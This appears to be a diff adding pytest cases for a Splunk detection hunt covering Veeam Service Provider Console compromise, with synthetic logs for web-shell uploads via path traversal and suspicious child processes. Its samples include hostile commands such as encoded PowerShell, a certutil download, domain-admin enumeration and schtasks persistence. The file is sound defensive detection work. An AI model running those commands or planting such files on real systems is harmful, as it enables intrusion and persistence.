+    return dict(_raw=cmd, t=t, host=host, EventCode=4688, Creator_Process_Name=parent, New_Process_Name=child, Process_Command_Line=cmd)
+
+
+def test_vspc_spl_log_signals():
+    cases = [
+        ("2026-11-24 10:01:02 Error [DownloadAcceptor] Suspicio file name rejected: x.aspx", "suspicio"),
+        (r"2026-11-24 10:01:03 Info Saving file C:\ProgramData\Veeam\Veeam Availability Console\Upload\..\..\..\inetpub\wwwroot\a.aspx", "saving file"),
+        ("2026-11-24 10:01:03 Info Saving file C:/ProgramData/Veeam/Upload/../../Windows/Temp/x.ps1", "saving file"),
+        (r"2026-11-24 10:01:04 Info Saving file C:\inetpub\wwwroot\aspnet_client\s.aspx", "saving file"),
+    ]
+    for raw, want in cases:
+        got = vspc_spl([_vlog(raw)])[0]
+        assert got and want in got.lower(), (raw, got)
+    assert vspc_spl([_vlog(cases[1][0])])[0].startswith("1 ")
+    # resolved or rooted paths with no "..": a web script dropped into the VSPC web UI folder, a binary in Temp
+    for raw in (r"2026-12-01 Saving file C:\Program Files\Veeam\Availability Console\Web UI\x.aspx", r"2026-12-01 Saving file C:\Windows\Temp\svc.exe",
+                r"Saving file to C:\inetpub\wwwroot\shell.aspx", r"Saving file as C:\ProgramData\..\Windows\Temp\a.exe",
+                r'Saving file into "C:\Windows\System32\evil.dll"', r"Saving file update.zip to C:\inetpub\wwwroot\s.aspx",
+                r"Saving file name=C:\inetpub\wwwroot\s.aspx"):
+        got = vspc_spl([_vlog(raw)])[0]
+        assert got and "saving file" in got.lower(), (raw, got)
+
+
+def vspc_base_hit(raw, spl=None):
+    """Splunk base-search term match for a VSPC log line: tokens, no stemming; * is a prefix wildcard, quoted phrases are substrings."""
+    spl = spl or _read(VSPC_SPL)
+    terms = re.search(r'source="\*Veeam Availability Console\*" \((.*?)\)\)', spl).group(1).split(" OR ")
+    tokens = [t.lower() for t in re.split(r"[^A-Za-z0-9_]+", raw) if t]
+    for t in terms:
+        quoted, t = t.startswith('"'), t.strip('"').lower()
+        if t.endswith("*") and any(k.startswith(t[:-1]) for k in tokens):
+            return True
+        if not t.endswith("*") and (t in raw.lower() if quoted and " " in t else t in tokens):
+            return True
+    return False
+
+
+def test_vspc_spl_base_search_keeps_cert_lines():
+    lines = [f"Agent certificates verification failed for {G1}", f"X509Certificate validation failed, agent {G1}",
+             f"Issued new certificates to agent {G1}", f"Info Replacing existing channels for agent {G1}"]
+    for raw in lines:
+        assert vspc_base_hit(raw), raw
+    for fail in lines[:2]:
+        assert vspc_spl([_vlog(fail, t=100), _vlog(lines[2], t=200)])[1], fail
+
+
+def test_vspc_spl_cert_failure_then_issuance():
+    fail = _vlog(f"Warn Agent {G1}: certificate validation failed (self-signed)", t=100)
+    issue = _vlog(f"Info Issued new certificate for agent {G1}", t=400)
+    chan = _vlog(f"Info Replacing existing channel for agent {G1}", t=500)
+    got = vspc_spl([fail, issue, chan])
+    assert got[0] is None, got  # the failure alone is context
+    assert got[1] and "same guid" in got[1].lower() and got[2] == got[1], got
+    alt = _vlog(f"Error Failed to verify agent certificate, agent id {G1}", t=100)
+    assert vspc_spl([alt, issue])[1], "other failure wording"
+    # "failover" in the issuance line; a per-request GUID in front of the agent GUID
+    assert vspc_spl([_vlog(f"Certificate validation failed for agent {G1}", t=100),
+                     _vlog(f"Certificate issued for agent {G1} via failover gateway", t=200)])[1]
+    assert vspc_spl([_vlog(f"[{G2}] Certificate validation failed for agent {G1}", t=100),
+                     _vlog(f"[9b1deb4d-0000-4bad-9bdd-2b0d7b3dcb6d] Certificate issued for agent {G1}", t=200)])[1]
+    # .NET SslStream wording (invalid / error), issuance lines naming the issuer, GUID case differences
+    for f in (f"Agent {G1}: The remote certificate is invalid according to the validation procedure.",
+              f"Agent {G1}: certificate validation error: RemoteCertificateChainErrors"):
+        assert vspc_spl([_vlog(f, t=100), issue])[1], f
+    for i in (f"Issued new certificate for agent {G1} (Thumbprint=AB12, Issuer=CN=Veeam Service Provider Console CA)",
+              f"Certificate issued to agent {G1}. Issuer: CN=Veeam Service Provider Console", f"Certificate issued to agent {G1.upper()}"):
+        assert vspc_spl([_vlog(f"Certificate validation failed for agent {G1}", t=0), _vlog(i, t=60)])[1], i
+    # other issuance wordings
+    for i in (f"Issued a new certificate for agent {G1}", f"Certificate for agent {G1} has been issued",
+              f"Agent {G1} certificate issued successfully", f"Issuing agent certificate for {G1}"):
+        assert vspc_spl([_vlog(f"Certificate validation failed for agent {G1}", t=0), _vlog(i, t=60)])[1], i
+    # multi-line .NET exception events: the failure word is on a later line
+    for f in (f"Certificate validation for agent {G1}\nSystem.Exception: failed",
+              f"Error Failed to accept connection from agent {G1}\r\nSystem.Security.Authentication.AuthenticationException: "
+              "The remote certificate is invalid according to the validation procedure."):
+        assert vspc_spl([_vlog(f, t=0), _vlog(f"Certificate issued to agent {G1}", t=60)])[1], f
+
+
+def test_vspc_spl_benign_logs():
+    issue = _vlog(f"Info Issued new certificate for agent {G1}", t=400)
+    benign = [
+        [issue],  # normal re-enrolment: issuance without a failure
+        [_vlog(f"Warn certificate validation failed for agent {G2}", t=100), issue],  # different GUID
+        [issue, _vlog(f"Warn certificate validation failed for agent {G1}", t=900)],  # issuance before the failure
+        [_vlog(f"Warn certificate validation failed for agent {G1}", t=100),
+         _vlog(f"Info Issued new certificate for agent {G1}", t=100 + 10 * 86400)],  # outside the window
+        [_vlog("Warn certificate validation failed (no agent id)", t=100), _vlog("Info Issued new certificate", t=200)],  # no GUID
+        [_vlog(r"Info Saving file C:\ProgramData\Veeam\Veeam Availability Console\Upload\backup-report.zip")],
+        [_vlog(r"Info Saving file D:\VeeamData\Logs\agent-3f2504e0.log")],
+        [_vlog("Warn Suspicious activity check passed")],
+        [_vlog(f"Info Agent {G1} connected, channel established")],
+        # benign save whose trailing text (a URL) mentions wwwroot
+        [_vlog(r"Saving file C:\ProgramData\Veeam\Reports\r.pdf (initiated by https://portal.example.com/wwwroot/report)")],
+        # CRL outage, then the next normal handshake naming the issuing CA
+        [_vlog(f"Agent {G1}: certificate revocation verification failed: revocation server offline", t=0),
+         _vlog(f"Agent {G1}: certificate issued by CN=Veeam Service Provider Console CA validated successfully", t=60)],
+        [_vlog(f"Agent {G1}: certificate expired, validation failed", t=0), _vlog(f"Agent {G1}: Issuer of client certificate: CN=VSPC", t=60)],
+        # "failover" is not a failure
+        [_vlog(f"Agent {G1}: certificate validation ok; failover gateway selected", t=0), _vlog(f"Agent {G1}: certificate issued for agent", t=100)],
+        # shared company GUID in front: failure on one agent, normal issuance to another
+        [_vlog(f"Company 11111111-2222-3333-4444-555555555555: agent {G1} certificate validation failed (clock skew)", t=0),
+         _vlog("Company 11111111-2222-3333-4444-555555555555: certificate issued for agent 7c9e6679-7425-40de-944b-e07fc1f90ae7", t=300)],
+        # company GUID only, agents named not by GUID: must not correlate on the company GUID
+        [_vlog("[Company 7c9e6679-7425-40de-944b-e07fc1f90ae7] Certificate validation failed for agent BACKUP01", t=0),
+         _vlog("[Company 7c9e6679-7425-40de-944b-e07fc1f90ae7] Certificate issued for agent WEB02", t=60)],
+        # the path scan stops at a paren or line break: later .config/.dll tokens are not the saved file
+        [_vlog(r"Saving file C:\ProgramData\Veeam\Reports\Monthly report.pdf (template from report.config)")],
+        [_vlog("Saving file C:\\ProgramData\\Veeam\\Reports\\r.pdf failed\n   at Veeam.AC.Reporting.ReportSaver.Save(String path)\n   at Veeam.AC.Reporting.dll")],
+        [_vlog(f"Agent {G1}: certificate verification succeeded", t=0), issue],
+    ]
+    for ev in benign:
+        assert not any(vspc_spl(ev)), (ev, vspc_spl(ev))
+
+
+def test_vspc_spl_process_spawns():
+    spl = _read(VSPC_SPL)
+    tuned = spl.replace(re.search(r'in\(host, ("[^)]*)\)', spl).group(0), 'in(host, "vspc01")')
+    for parent in (VSPC_BIN + r"\Web UI\Veeam.VSPortal.exe", VSPC_BIN + r"\Server\Veeam.Manager.Agent.exe",
+                   VSPC_BIN + r"\Veeam.MBP.Service.exe", VSPC_BIN + r"\Veeam.MBP.Agent.exe", r"C:\Program Files\Veeam\Management Agent\ManagementAgent.exe"):
+        for child, cmd in ((r"C:\Windows\System32\cmd.exe", "cmd.exe /c whoami"),
+                           (r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell -enc SQBFAFgA"),
+                           (r"C:\Windows\System32\certutil.exe", "certutil -urlcache -f http://x/a a"),
+                           (r"C:\Windows\System32\rundll32.exe", r"rundll32 c:\users\public\a.dll,Run"),
+                           (r"C:\Windows\System32\net.exe", "net group \"domain admins\" /domain"),
+                           (r"C:\Windows\System32\nltest.exe", "nltest /dclist:corp"),
+                           (r"C:\Windows\System32\wbem\WMIC.exe", "wmic process list"),
+                           (r"C:\Windows\System32\schtasks.exe", "schtasks /create /tn x /tr c:\\x.exe"),
+                           (r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell_ise.exe", "powershell_ise.exe")):
+            for xml in (None, True, False):
+                got = vspc_spl([_vproc(parent, child, cmd, xml)], tuned)[0]
+                assert got and got.startswith("1 "), (parent, child, xml, got)
+    # server-only binaries count without the host list
+    for parent in (VSPC_BIN + r"\Web UI\Veeam.VSPortal.exe", VSPC_BIN + r"\Veeam.MBP.Service.exe"):
+        assert vspc_spl([_vproc(parent, r"C:\Windows\System32\cmd.exe", "cmd.exe /c whoami")])[0], parent
+
+
+def test_vspc_spl_process_rows_have_no_agent_guid():
+    # the GUID rex must not pick up the Sysmon provider GUID or a ProcessGuid on process events
+    raw = "<Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/> cmd.exe /c whoami"
+    ev = dict(_vproc(VSPC_BIN + r"\Web UI\Veeam.VSPortal.exe", r"C:\Windows\System32\cmd.exe", "cmd.exe /c whoami"), _raw=raw)
+    rows = []
+    assert vspc_spl([ev], rows_out=rows)[0]
+    assert rows[0]["agent_guid"] == "-", rows[0].get("agent_guid")
+
+
+def test_vspc_spl_benign_processes():
+    agent = VSPC_BIN + r"\Server\Veeam.Manager.Agent.exe"
+    w3wp = r"C:\Windows\System32\inetsrv\w3wp.exe"
+    for parent, child, cmd in ((agent, r"C:\Windows\System32\conhost.exe", "conhost.exe 0xffffffff"),
+                               (agent, r"C:\Windows\System32\msiexec.exe", "msiexec /i VeeamAgent.msi /qn"),
+                               (r"C:\Windows\explorer.exe", r"C:\Windows\System32\cmd.exe", "cmd.exe"),
+                               (w3wp, r"C:\Windows\System32\cmd.exe", "cmd.exe /c whoami")):  # w3wp on a host not in the VSPC list
+        assert not any(vspc_spl([_vproc(parent, child, cmd)])), (parent, child)
+    # tunable lists: the VSPC host list enables w3wp, the command-line allowlist drops a known maintenance child
+    spl = _read(VSPC_SPL)
+    hosts = re.search(r'in\(host, ("[^)]*)\)', spl)
+    allow = re.search(r'NOT match\(cmdline, "((?:[^"\\]|\\.)*)"\)', spl)
+    assert hosts and allow, "host list or allowlist missing"
+    shell = _vproc(w3wp, r"C:\Windows\System32\cmd.exe", "cmd.exe /c whoami")
+    assert vspc_spl([shell], spl.replace(hosts.group(0), 'in(host, "vspc01")'))[0]
+    # the management agent runs on every managed computer: off the VSPC host list it is routine
+    for host, child, cmd in (("FS01.customer.local", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                              r"powershell.exe -ExecutionPolicy Bypass -File C:\Windows\Temp\VeeamScripts\collect_inventory.ps1"),
+                             ("LAPTOP-42", r"C:\Windows\System32\tasklist.exe", "tasklist.exe /fo csv")):
+        for p in (VSPC_BIN + r"\CommunicationAgent\Veeam.MBP.Agent.exe", agent, r"C:\Program Files\Veeam\Management Agent\ManagementAgent.exe"):
+            assert not any(vspc_spl([_vproc(p, child, cmd, host=host)])), (host, p)
+    maint = _vproc(agent, r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", r"powershell -File C:\Scripts\vspc-maint.ps1")
+    spl = spl.replace(hosts.group(0), 'in(host, "vspc01")')
+    assert vspc_spl([maint], spl)[0], "default allowlist must not drop it"
+    assert not vspc_spl([maint], spl.replace(allow.group(1), r"(?i)vspc-maint\.ps1"))[0]
+
+
+def test_vspc_spl_structure():
+    spl = _read(VSPC_SPL)
+    assert spl, "VSPC SPL hunt missing"
+    assert spl.index("| where sig_") < spl.index("| fillnull") < spl.index("| eventstats")
+    _pin(spl, "| eventstats min(fail_t) AS first_fail BY host, agent_guid")  # the emulator groups by hand
+    assert "sourcetype=" not in spl and 'source="*Sysmon/Operational"' in spl and 'source="*WinEventLog:Security"' in spl
+    assert "ioc" not in spl.lower()  # no IOCs were published: behaviour only
+
 
 if __name__ == "__main__":
     failed = 0
